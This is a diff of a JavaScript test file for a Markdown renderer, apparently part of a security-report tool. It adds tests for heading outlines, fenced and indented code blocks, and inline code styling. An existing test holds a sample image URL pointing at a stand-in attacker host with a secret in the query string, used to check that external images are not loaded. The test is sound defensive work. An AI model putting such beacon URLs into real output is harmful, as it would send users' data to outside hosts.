@@ -13,6 +13,40 @@ function render(text) {
   return renderToStaticMarkup(createElement(md.Markdown, { text }));
 }
 
+test("the report outline can use real headings without splitting the Markdown document", () => {
+  const text = [
+    "Preamble with [a reference][link].",
+    "",
+    "# Title",
+    "## **Summary** ##",
+    "~~~",
+    "## In a fence",
+    "~~~",
+    "",
+    "    ## In an indented block",
+    "",
+    "  ### First",
+    "### First",
+    "###NoSpace",
+    "",
+    "Appendix",
+    "--------",
+    "",
+    "[link]: https://example.com/",
+    "",
+    "````",
+    "```",
+    "## Still fenced",
+    "End of report.",
+  ].join("\r\n");
+  const html = renderToStaticMarkup(createElement(md.Markdown, { text, semanticHeadings: true }));
+  assert.deepEqual(html.match(/<h[1-6]>/g), ["<h1>", "<h2>", "<h3>", "<h3>", "<h2>"]);
+  assert.match(html, /Preamble with <a [^>]*href="https:\/\/example.com\/"/);
+  assert.match(html, /## In a fence/);
+  assert.match(html, /## Still fenced\r?\nEnd of report\./);
+  assert.doesNotMatch(render(text), /<h[1-4]>/);
+});
+
 test("an external image renders as a link with its alt text and URL, not an <img>", () => {
   const url = "https://attacker.example/leak?data=SECRET";
   const html = render(`see ![beacon](${url})`);
@@ -82,4 +116,35 @@ test("sameOriginImageSrc allows only same-origin /api/ and /uploads/ paths", () 
   }
   // Without a known page origin an absolute URL is never trusted.
   assert.equal(allow("http://127.0.0.1:8080/api/a.png", undefined), undefined);
+});
+
+test("untagged and indented code blocks render as block code instead of inline code", () => {
+  const untagged = render("```\n1. Send POST /api/login\n2. Observe 200 OK\n```");
+  assert.match(
+    untagged,
+    /<pre [^>]*><code class="block font-mono text-xs">1\. Send POST \/api\/login\n2\. Observe 200 OK\n<\/code><\/pre>/,
+  );
+  assert.doesNotMatch(untagged, /px-1 py-0\.5/);
+  assert.doesNotMatch(untagged, /break-all/);
+
+  const singleLine = render("```\ncurl https://target.example/health\n```");
+  assert.match(
+    singleLine,
+    /<pre [^>]*><code class="block font-mono text-xs">curl https:\/\/target\.example\/health\n<\/code><\/pre>/,
+  );
+
+  const indented = render("    step 1\n    step 2\n");
+  assert.match(indented, /<pre [^>]*><code class="block font-mono text-xs">step 1\nstep 2\n<\/code><\/pre>/);
+
+  const tagged = render("```http\nGET / HTTP/1.1\n```");
+  assert.match(
+    tagged,
+    /<pre [^>]*><code class="block font-mono text-xs language-http">GET \/ HTTP\/1\.1\n<\/code><\/pre>/,
+  );
+
+  const inline = render("Run `curl -i` on the host");
+  assert.match(
+    inline,
+    /<p [^>]*>Run <code class="break-all rounded bg-muted px-1 py-0\.5 font-mono text-\[0\.85em\]">curl -i<\/code> on the host<\/p>/,
+  );
 });
